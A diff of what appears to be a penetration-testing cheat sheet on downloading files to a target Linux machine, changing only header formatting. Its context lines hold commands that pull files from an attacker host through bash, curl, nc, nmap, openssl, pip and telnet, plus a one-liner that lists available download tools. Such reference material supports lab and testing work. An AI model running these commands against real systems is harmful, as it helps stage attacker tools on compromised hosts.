@@ -16,7 +16,7 @@
 tools=("bash" "curl" "lwp-download" "nc" "nc.traditional" "nmap" "openssl" "pip" "*telnet" "wget"); echo '[*] teminal - file download - available options'; for tool in $tools; do echo "   [*] $tool"; find /etc /bin /usr/bin /usr/lib /usr/sbin /usr/local/bin /usr/local/lib /usr/local/sbin /opt -type f -executable -name "$tool" 2>/dev/null; echo ''; done;
 ```
 
-## bash (HTTP)
+## `bash` (HTTP)
 
 [https://www.gnu.org/software/bash/](https://www.gnu.org/software/bash/)
 
@@ -57,7 +57,7 @@ bash -c '{ echo -ne "GET $ATT_PATH$RFILE HTTP/1.0\r\nHost: $ATT_HOST:$ATT_PORT\r
   </kbd>
 </p>
 
-## curl (HTTP; HTTPS)
+## `curl` (HTTP; HTTPS)
 
 [https://linux.die.net/man/1/curl](https://linux.die.net/man/1/curl)
 
@@ -119,7 +119,7 @@ curl -k https://$ATT_HOST:$ATT_PORT$ATT_PATH$RFILE -o $PWD/$RFILE; md5sum $PWD/$
 
 **NOTE**: `-k` disables X.509 certificate validation
 
-## lwp-download (HTTP)
+## `lwp-download` (HTTP)
 
 [https://linux.die.net/man/1/lwp-download](https://linux.die.net/man/1/lwp-download)
 
@@ -158,7 +158,7 @@ lwp-download http://$ATT_HOST:$ATT_PORT$ATT_PATH$RFILE $PWD/$RFILE; md5sum $PWD/
   </kbd>
 </p>
 
-## nc/nc.traditional (HTTP)
+## `nc`/`nc.traditional` (HTTP)
 
 [https://linux.die.net/man/1/nc](https://linux.die.net/man/1/nc)
 
@@ -198,7 +198,7 @@ echo -e "GET $ATT_PATH$RFILE HTTP/1.1\r\nHost: $ATT_HOST:$ATT_PORT\r\n\r\n" | nc
   </kbd>
 </p>
 
-## nmap (HTTP/HTTPS)
+## `nmap` (HTTP/HTTPS)
 
 [https://linux.die.net/man/1/nmap](https://linux.die.net/man/1/nmap)
 
@@ -274,7 +274,7 @@ nmap -p $ATT_PORT $ATT_HOST --script http-fetch --script-args http-fetch.destina
 tmp_dl_file=$(find /tmp -type f -name "$RFILE" 2>/dev/null | grep '/tmp/tmp\.' | grep "$RFILE"); tmp_dl_dir=$(echo $tmp_dl_file | head -c 20); mv $tmp_dl_file $PWD/$RFILE; md5sum $PWD/$RFILE; rm -rf $tmp_dl_dir;
 ```
 
-## openssl (HTTPS)
+## `openssl` (HTTPS)
 
 [https://linux.die.net/man/1/openssl](https://linux.die.net/man/1/openssl)
 
@@ -313,7 +313,7 @@ echo -e "GET $ATT_PATH$RFILE HTTP/1.1\r\nHost: $ATT_HOST:$ATT_PORT\r\n\r\n" | op
   </kbd>
 </p>
 
-## pip (HTTP)
+## `pip` (HTTP)
 
 [https://pip.pypa.io/en/stable/cli/pip_install/](https://pip.pypa.io/en/stable/cli/pip_install/)
 
@@ -367,7 +367,7 @@ tmp_dl_dir=$(find /tmp -type f -name "setup.py" 2>/dev/null | grep '/tmp/tmp\.' 
   </kbd>
 </p>
 
-## telnet (HTTP)
+## `telnet` (HTTP)
 
 [https://linux.die.net/man/1/telnet](https://linux.die.net/man/1/telnet)
 
@@ -423,7 +423,7 @@ cat $PWD/$RFILE.b64 | base64 -d $PWD/$RFILE; rm $PWD/$RFILE.b64; md5sum $PWD/$RF
   </kbd>
 </p>
 
-## wget (HTTP; HTTPS)
+## `wget` (HTTP; HTTPS)
 
 [https://linux.die.net/man/1/wget](https://linux.die.net/man/1/wget)
 
